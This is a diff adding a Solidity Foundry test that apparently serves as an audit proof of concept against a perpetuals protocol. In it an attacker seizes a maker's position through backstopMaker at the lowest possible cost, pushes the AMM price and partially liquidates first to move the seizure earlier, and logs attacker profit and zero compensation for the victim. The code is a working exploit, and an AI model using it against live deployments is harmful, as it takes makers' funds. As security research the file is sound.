@@ -1,0 +1,531 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+pragma solidity 0.8.30;
+
+import {Base} from "../UnitBase.sol";
+import {Perp} from "../../src/Perp.sol";
+import {SafeTransferLib} from "@solady/src/utils/SafeTransferLib.sol";
+import "../../src/libraries/Constants.sol";
+import "../../src/libraries/Errors.sol";
+import "../../src/libraries/Structs.sol";
+import {console2} from "forge-std/console2.sol";
+import {SafeCastLib} from "@solady/src/utils/SafeCastLib.sol";
+import {TickMath} from "@uniswap/v4-core/src/libraries/TickMath.sol";
+import {LiquidityAmounts as LiqAmts} from "@uniswap/v4-core/test/utils/LiquidityAmounts.sol";
+import {FixedPointMathLib} from "@solady/src/utils/FixedPointMathLib.sol";
+import {SignedFixedPointMathLib} from "../../src/libraries/SignedFixedPointMathLib.sol";
+import {BalanceDelta as Delta} from "@uniswap/v4-core/src/types/BalanceDelta.sol";
+
+contract BackstopEcon is Base {
+    using SafeTransferLib for address;
+    using SafeCastLib for *;
+    using FixedPointMathLib for *;
+    using SignedFixedPointMathLib for *;
+
+    Perp public perp;
+    uint256 public makerId;
+    uint256 public takerId;
+    uint256 public filler; // small second maker to supply residual capacity
+    address public ATTACKER = makeAddr("ATTACKER");
+    address public FILLER_OPENER = makeAddr("FILLER_OPENER");
+    uint256 public EXTRA_DRIFT_STEPS = vm.envOr("EXTRA_DRIFT", uint256(0));
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+
+        deal(USDC, MAKER_1_OPENER, MAKER_1_MARGIN);
+        vm.startPrank(MAKER_1_OPENER);
+        USDC.safeApprove(address(perp), MAKER_1_MARGIN);
+        makerId = perp.openMaker(maker1Params);
+        vm.stopPrank();
+
+        // wide, small second maker so residual dust always has capacity to land in
+        deal(USDC, FILLER_OPENER, 100e6);
+        vm.startPrank(FILLER_OPENER);
+        USDC.safeApprove(address(perp), 100e6);
+        filler = perp.openMaker(
+            OpenMakerParams({
+                holder: FILLER_OPENER,
+                margin: 50e6,
+                tickLower: MAKER_2_TICK_LOWER,
+                tickUpper: MAKER_2_TICK_UPPER,
+                liquidity: 20000000,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+        vm.stopPrank();
+    }
+
+    /* ------------------------------------------------------------------ */
+    /*  local re-implementation of PerpLogic.valPnl / markPrice for maker  */
+    /* ------------------------------------------------------------------ */
+
+    function _markNow() internal view returns (uint256) {
+        (,, uint256 ammPrice,) = perp.poolState();
+        uint256 index = identityBeacon.index();
+        PricePair memory emas = _emas();
+        return PRICING.fairPrice(ammPrice, index, emas.ammPrice, emas.index);
+    }
+
+    function _emas() internal view returns (PricePair memory) {
+        // s.emas is not exposed; reconstruct from rates()/touch by calling touch first in the caller
+        // instead read via the RatesAndEmasRefreshed event is awkward -> use storage slot probing
+        // PerpStorage layout: slot of `s` is 4 (name_,symbol_,tokenUri_ occupy 0..2? ) -> use vm.load scan is fragile.
+        // Simpler: emas equal the values after the most recent touch in the same block, which we force.
+        return _emasFromStorage();
+    }
+
+    // PerpStorage `s` is declared after name_, symbol_, tokenUri_ (slots 0,1,2). Modules follows.
+    // Struct PerpStorage first member ordering is checked empirically in test below.
+    function _emasFromStorage() internal view returns (PricePair memory p) {
+        for (uint256 slot = 3; slot < 40; slot++) {
+            bytes32 w = vm.load(address(perp), bytes32(slot));
+            uint128 lo = uint128(uint256(w));
+            uint128 hi = uint128(uint256(w) >> 128);
+            // emas are two uint128 price values around 50*Q96
+            if (lo > INITIAL_INDEX / 4 && lo < INITIAL_INDEX * 8 && hi > INITIAL_INDEX / 4 && hi < INITIAL_INDEX * 8) {
+                return PricePair({ammPrice: lo, index: hi});
+            }
+        }
+        revert("emas not found");
+    }
+
+    function _valEquity() internal view returns (uint256 val, int256 equity, uint256 ratioE6) {
+        Position memory pos = perp.positions(makerId);
+        Maker memory mk = perp.makerDetails(makerId);
+        (, uint160 sqrtP,,) = perp.poolState();
+        uint160 sqrtPl = TickMath.getSqrtPriceAtTick(mk.tickLower);
+        uint160 sqrtPu = TickMath.getSqrtPriceAtTick(mk.tickUpper);
+        uint256 mark = _markNow();
+
+        (uint256 perps, uint256 usd) = LiqAmts.getAmountsForLiquidity(sqrtP, sqrtPl, sqrtPu, mk.liquidity);
+        uint256 liquidityVal = perps.fullMulDivN(mark, Q96_RES) + usd;
+        int256 residualVal = pos.delta.amount0().sFullMulDiv(mark.toInt256(), Q96, false) + pos.delta.amount1();
+        val = liquidityVal;
+        // NOTE: ignores unsettled funding/util fees, so this is an approximation of marginBefore
+        equity = int256(uint256(pos.margin)) + liquidityVal.toInt256() + residualVal;
+        ratioE6 = equity <= 0 ? 0 : uint256(equity).fullMulDiv(E6, val + 1);
+    }
+
+    function _tryBackstop(uint128 marginIn) internal returns (bool ok) {
+        uint256 snapId = vm.snapshotState();
+        deal(USDC, ATTACKER, marginIn);
+        vm.startPrank(ATTACKER);
+        USDC.safeApprove(address(perp), marginIn);
+        try perp.backstopMaker(makerId, marginIn, ATTACKER) {
+            ok = true;
+        } catch {
+            ok = false;
+        }
+        vm.stopPrank();
+        vm.revertToState(snapId);
+    }
+
+    function _minMarginIn() internal returns (uint128) {
+        uint128 lo = 0;
+        uint128 hi = 1;
+        while (hi < 400e6 && !_tryBackstop(hi)) hi *= 2;
+        require(_tryBackstop(hi), "not backstoppable at any size");
+        while (hi - lo > 100) {
+            uint128 mid = lo + (hi - lo) / 2;
+            if (_tryBackstop(mid)) hi = mid;
+            else lo = mid;
+        }
+        return hi;
+    }
+
+    /// @notice walk the market toward the backstop boundary and fire as soon as the gate opens
+    function test_backstopAtBoundary() public {
+        // taker long makes the maker short and puts the market into a funding regime
+        deal(USDC, TAKER_1_OPENER, TAKER_1_MARGIN);
+        vm.startPrank(TAKER_1_OPENER);
+        USDC.safeApprove(address(perp), TAKER_1_MARGIN);
+        takerId = perp.openTaker(taker1Params);
+        vm.stopPrank();
+
+        updateBeacon(INITIAL_INDEX * 3 / 2);
+        perp.touch();
+
+        // advance in fine steps, firing the instant the backstop gate opens
+        bool open;
+        for (uint256 i = 0; i < 400; i++) {
+            skip(10 minutes);
+            perp.touch();
+            if (_tryBackstop(400e6)) {
+                open = true;
+                break;
+            }
+        }
+        require(open, "gate never opened");
+
+        (uint256 val, int256 equity, uint256 ratio) = _valEquity();
+        console2.log("--- at the instant the backstop gate opens ---");
+        console2.log("val (USDC 6dp)      ", val);
+        console2.log("equity (USDC 6dp)   ", equity);
+        console2.log("equity/val (e6)     ", ratio);
+
+        uint128 minIn = _minMarginIn();
+        console2.log("minimal marginIn    ", uint256(minIn));
+        console2.log("maker original deposit", uint256(MAKER_1_MARGIN));
+
+        // fire
+        deal(USDC, ATTACKER, minIn);
+        vm.startPrank(ATTACKER);
+        USDC.safeApprove(address(perp), minIn);
+        perp.backstopMaker(makerId, minIn, ATTACKER);
+        vm.stopPrank();
+
+        assertEq(perp.ownerOf(makerId), ATTACKER, "nft seized");
+        assertEq(USDC.balanceOf(MAKER_1_HOLDER), 0, "victim compensated 0");
+
+        // taker closes so capacity frees up
+        vm.prank(TAKER_1_HOLDER);
+        perp.adjustTaker(
+            AdjustTakerParams({posId: takerId, marginDelta: 0, perpDelta: -TAKER_1_PERP_DELTA, amt1Limit: 0})
+        );
+
+        // attacker unwinds fully
+        Maker memory mk = perp.makerDetails(makerId);
+        vm.startPrank(ATTACKER);
+        perp.adjustMaker(
+            AdjustMakerParams({
+                posId: makerId,
+                marginDelta: 0,
+                liquidityDelta: -int128(mk.liquidity),
+                amt0Limit: 0,
+                amt1Limit: 0
+            })
+        );
+        Position memory p = perp.positions(makerId);
+        if (p.delta.amount0() != 0) {
+            perp.adjustTaker(
+                AdjustTakerParams({
+                    posId: makerId,
+                    marginDelta: 0,
+                    perpDelta: -int256(p.delta.amount0()),
+                    amt1Limit: p.delta.amount0() > 0 ? 0 : type(uint256).max
+                })
+            );
+        }
+        vm.stopPrank();
+
+        uint256 out = USDC.balanceOf(ATTACKER);
+        console2.log("attacker USDC out   ", out);
+        console2.log("attacker cost       ", uint256(minIn));
+        if (out >= minIn) console2.log("ATTACKER NET PROFIT ", out - minIn);
+        else console2.log("ATTACKER NET LOSS   ", minIn - out);
+        console2.log("victim USDC         ", USDC.balanceOf(MAKER_1_HOLDER));
+    }
+
+    /// @notice amplification (1): partial liquidate first to shrink `val`, then backstop
+    function test_preShrinkThenBackstop() public {
+        deal(USDC, TAKER_1_OPENER, TAKER_1_MARGIN);
+        vm.startPrank(TAKER_1_OPENER);
+        USDC.safeApprove(address(perp), TAKER_1_MARGIN);
+        takerId = perp.openTaker(taker1Params);
+        vm.stopPrank();
+
+        updateBeacon(INITIAL_INDEX * 3 / 2);
+        perp.touch();
+
+        bool open;
+        for (uint256 i = 0; i < 400; i++) {
+            skip(10 minutes);
+            perp.touch();
+            if (_tryBackstop(400e6)) {
+                open = true;
+                break;
+            }
+        }
+        require(open, "gate never opened");
+
+        // let it drift deeper so equity/val is well below 0.8 (the regime the claim assumes)
+        for (uint256 i = 0; i < EXTRA_DRIFT_STEPS; i++) {
+            skip(10 minutes);
+            perp.touch();
+        }
+
+        uint128 baselineMinIn = _minMarginIn();
+        console2.log("baseline minimal marginIn", uint256(baselineMinIn));
+
+        // find the largest liquidity fraction (bps) that still leaves the position backstoppable
+        Maker memory mk0 = perp.makerDetails(makerId);
+        uint256 bestBps;
+        uint128 bestMinIn = baselineMinIn;
+        for (uint256 bps = 1; bps <= 5000; bps += (bps < 20 ? 1 : 25)) {
+            uint256 snapId = vm.snapshotState();
+            uint128 amt = uint128((uint256(mk0.liquidity) * bps) / 10000);
+            if (amt == 0) { vm.revertToState(snapId); continue; }
+            bool ok = true;
+            vm.prank(ATTACKER);
+            try perp.liquidateMaker(makerId, ATTACKER, amt) {} catch {
+                ok = false;
+            }
+            if (ok && _tryBackstop(400e6)) {
+                uint128 m = _minMarginIn();
+                if (m < bestMinIn) {
+                    bestMinIn = m;
+                    bestBps = bps;
+                }
+            }
+            vm.revertToState(snapId);
+        }
+        console2.log("best pre-shrink bps      ", bestBps);
+        console2.log("min marginIn after shrink", uint256(bestMinIn));
+
+        if (bestBps == 0) {
+            console2.log("pre-shrink gave no improvement");
+            return;
+        }
+
+        // execute the amplified version end to end
+        uint128 amt2 = uint128((uint256(mk0.liquidity) * bestBps) / 10000);
+        vm.prank(ATTACKER);
+        perp.liquidateMaker(makerId, ATTACKER, amt2);
+        uint256 liqFeeEarned = USDC.balanceOf(ATTACKER);
+        console2.log("liq fee earned by attacker", liqFeeEarned);
+
+        uint128 minIn2 = _minMarginIn();
+        deal(USDC, ATTACKER, liqFeeEarned + minIn2);
+        vm.startPrank(ATTACKER);
+        USDC.safeApprove(address(perp), minIn2);
+        perp.backstopMaker(makerId, minIn2, ATTACKER);
+        vm.stopPrank();
+
+        vm.prank(TAKER_1_HOLDER);
+        perp.adjustTaker(
+            AdjustTakerParams({posId: takerId, marginDelta: 0, perpDelta: -TAKER_1_PERP_DELTA, amt1Limit: 0})
+        );
+
+        Maker memory mk = perp.makerDetails(makerId);
+        vm.startPrank(ATTACKER);
+        perp.adjustMaker(
+            AdjustMakerParams({
+                posId: makerId,
+                marginDelta: 0,
+                liquidityDelta: -int128(mk.liquidity),
+                amt0Limit: 0,
+                amt1Limit: 0
+            })
+        );
+        Position memory p = perp.positions(makerId);
+        if (p.delta.amount0() != 0) {
+            perp.adjustTaker(
+                AdjustTakerParams({
+                    posId: makerId,
+                    marginDelta: 0,
+                    perpDelta: -int256(p.delta.amount0()),
+                    amt1Limit: p.delta.amount0() > 0 ? 0 : type(uint256).max
+                })
+            );
+        }
+        vm.stopPrank();
+
+        uint256 out = USDC.balanceOf(ATTACKER);
+        console2.log("attacker USDC out (amplified)", out);
+        console2.log("attacker capital outlay      ", uint256(minIn2));
+        console2.log("attacker net profit          ", out - minIn2 - liqFeeEarned);
+        console2.log("victim USDC                  ", USDC.balanceOf(MAKER_1_HOLDER));
+    }
+
+    /// @notice counterfactual: same instant, but the position is liquidated instead
+    function test_liquidationCounterfactual() public {
+        deal(USDC, TAKER_1_OPENER, TAKER_1_MARGIN);
+        vm.startPrank(TAKER_1_OPENER);
+        USDC.safeApprove(address(perp), TAKER_1_MARGIN);
+        takerId = perp.openTaker(taker1Params);
+        vm.stopPrank();
+
+        updateBeacon(INITIAL_INDEX * 3 / 2);
+        perp.touch();
+
+        bool open;
+        for (uint256 i = 0; i < 400; i++) {
+            skip(10 minutes);
+            perp.touch();
+            if (_tryBackstop(400e6)) {
+                open = true;
+                break;
+            }
+        }
+        require(open, "gate never opened");
+
+        vm.prank(TAKER_1_HOLDER);
+        perp.adjustTaker(
+            AdjustTakerParams({posId: takerId, marginDelta: 0, perpDelta: -TAKER_1_PERP_DELTA, amt1Limit: 0})
+        );
+
+        Maker memory mk = perp.makerDetails(makerId);
+        vm.prank(LIQUIDATOR);
+        perp.liquidateMaker(makerId, LIQUIDATION_FEE_RECIPIENT, mk.liquidity);
+
+        Position memory p = perp.positions(makerId);
+        if (p.delta.amount0() != 0) {
+            vm.prank(MAKER_1_HOLDER);
+            perp.adjustTaker(
+                AdjustTakerParams({
+                    posId: makerId,
+                    marginDelta: 0,
+                    perpDelta: -int256(p.delta.amount0()),
+                    amt1Limit: p.delta.amount0() > 0 ? 0 : type(uint256).max
+                })
+            );
+        }
+        console2.log("owner USDC after liquidation", USDC.balanceOf(MAKER_1_HOLDER));
+        console2.log("liq fee recipient          ", USDC.balanceOf(LIQUIDATION_FEE_RECIPIENT));
+    }
+
+    /* ---------------- amplification (2): same-block AMM push ---------------- */
+
+    /// @dev open the largest taker long the pool/impact-band allows, from ATTACKER
+    function _maxPush() internal returns (int256 size) {
+        int256 lo = 0;
+        int256 hi = 5e6; // 5 perps
+        while (hi - lo > 20000) {
+            int256 mid = lo + (hi - lo) / 2;
+            uint256 sn = vm.snapshotState();
+            deal(USDC, ATTACKER, 10_000e6);
+            vm.startPrank(ATTACKER);
+            USDC.safeApprove(address(perp), type(uint256).max);
+            bool ok = true;
+            try perp.openTaker(
+                OpenTakerParams({holder: ATTACKER, margin: 5_000e6, perpDelta: mid, amt1Limit: type(uint256).max})
+            ) {} catch { ok = false; }
+            vm.stopPrank();
+            vm.revertToState(sn);
+            if (ok) lo = mid; else hi = mid;
+        }
+        return lo;
+    }
+
+    function _pushThenBackstop() internal returns (bool ok, int256 pushed) {
+        uint256 sn = vm.snapshotState();
+        pushed = _maxPush();
+        if (pushed > 0) {
+            deal(USDC, ATTACKER, 10_000e6);
+            vm.startPrank(ATTACKER);
+            USDC.safeApprove(address(perp), type(uint256).max);
+            perp.openTaker(
+                OpenTakerParams({holder: ATTACKER, margin: 5_000e6, perpDelta: pushed, amt1Limit: type(uint256).max})
+            );
+            vm.stopPrank();
+        }
+        ok = _tryBackstop(400e6);
+        vm.revertToState(sn);
+    }
+
+    function test_ammPushWidensTriggerBand() public {
+        deal(USDC, TAKER_1_OPENER, TAKER_1_MARGIN);
+        vm.startPrank(TAKER_1_OPENER);
+        USDC.safeApprove(address(perp), TAKER_1_MARGIN);
+        takerId = perp.openTaker(taker1Params);
+        vm.stopPrank();
+
+        updateBeacon(INITIAL_INDEX * 3 / 2);
+        perp.touch();
+
+        uint256 root = vm.snapshotState();
+
+        // pass 1: find the step at which the plain backstop gate opens
+        uint256 plainStep = type(uint256).max;
+        for (uint256 i = 0; i < 400; i++) {
+            skip(10 minutes);
+            perp.touch();
+            if (_tryBackstop(400e6)) { plainStep = i; break; }
+        }
+        require(plainStep != type(uint256).max, "gate never opened");
+        vm.revertToState(root);
+        console2.log("plain gate opens at step", plainStep);
+
+        // pass 2: walk to a few steps before that and test the push-assisted gate
+        uint256 start = plainStep > 6 ? plainStep - 6 : 0;
+        for (uint256 i = 0; i < start; i++) { skip(10 minutes); perp.touch(); }
+
+        for (uint256 i = start; i < plainStep; i++) {
+            skip(10 minutes);
+            perp.touch();
+            (,, uint256 rBefore) = _valEquity();
+            (bool okp, int256 sz) = _pushThenBackstop();
+            console2.log("step", i);
+            console2.log("   approx equity/val e6 (pre-fee)", rBefore);
+            console2.log("   max push perps 6dp", uint256(sz));
+            console2.log("   push-assisted backstop possible?", okp);
+            if (okp) {
+                console2.log("AMM PUSH ADVANCED SEIZURE BY STEPS", plainStep - i);
+                return;
+            }
+        }
+        console2.log("AMM push gave NO advantage over the plain gate");
+    }
+
+    /// @notice full round trip for amplification (2): push, seize, unpush, unwind
+    function test_ammPushFullRoundTrip() public {
+        deal(USDC, TAKER_1_OPENER, TAKER_1_MARGIN);
+        vm.startPrank(TAKER_1_OPENER);
+        USDC.safeApprove(address(perp), TAKER_1_MARGIN);
+        takerId = perp.openTaker(taker1Params);
+        vm.stopPrank();
+
+        updateBeacon(INITIAL_INDEX * 3 / 2);
+        perp.touch();
+
+        for (uint256 i = 0; i < 330; i++) { skip(10 minutes); perp.touch(); }
+
+        // sanity: plain backstop must NOT be possible here
+        require(!_tryBackstop(400e6), "plain backstop already possible");
+
+        int256 push = _maxPush();
+        console2.log("push size (perps 6dp)", uint256(push));
+
+        uint256 spend = 10_000e6;
+        deal(USDC, ATTACKER, spend);
+        vm.startPrank(ATTACKER);
+        USDC.safeApprove(address(perp), type(uint256).max);
+        uint256 pushId = perp.openTaker(
+            OpenTakerParams({holder: ATTACKER, margin: 5_000e6, perpDelta: push, amt1Limit: type(uint256).max})
+        );
+        vm.stopPrank();
+        (,, uint256 ammAfter,) = perp.poolState();
+        console2.log("amm price after push (x2^96)", ammAfter);
+
+        uint128 minIn = _minMarginIn();
+        console2.log("minimal marginIn with push", uint256(minIn));
+
+        vm.startPrank(ATTACKER);
+        perp.backstopMaker(makerId, minIn, ATTACKER);
+        // reverse the push
+        perp.adjustTaker(AdjustTakerParams({posId: pushId, marginDelta: 0, perpDelta: -push, amt1Limit: 0}));
+        vm.stopPrank();
+
+        vm.prank(TAKER_1_HOLDER);
+        perp.adjustTaker(
+            AdjustTakerParams({posId: takerId, marginDelta: 0, perpDelta: -TAKER_1_PERP_DELTA, amt1Limit: 0})
+        );
+
+        Maker memory mk = perp.makerDetails(makerId);
+        vm.startPrank(ATTACKER);
+        perp.adjustMaker(
+            AdjustMakerParams({posId: makerId, marginDelta: 0, liquidityDelta: -int128(mk.liquidity), amt0Limit: 0, amt1Limit: 0})
+        );
+        Position memory p2 = perp.positions(makerId);
+        if (p2.delta.amount0() != 0) {
+            perp.adjustTaker(
+                AdjustTakerParams({
+                    posId: makerId, marginDelta: 0, perpDelta: -int256(p2.delta.amount0()),
+                    amt1Limit: p2.delta.amount0() > 0 ? 0 : type(uint256).max
+                })
+            );
+        }
+        vm.stopPrank();
+
+        uint256 out = USDC.balanceOf(ATTACKER);
+        console2.log("attacker USDC start        ", spend);
+        console2.log("attacker USDC end          ", out);
+        if (out >= spend) console2.log("NET PROFIT (incl push cost)", out - spend);
+        else console2.log("NET LOSS  (incl push cost) ", spend - out);
+        console2.log("victim USDC                ", USDC.balanceOf(MAKER_1_HOLDER));
+    }
+}
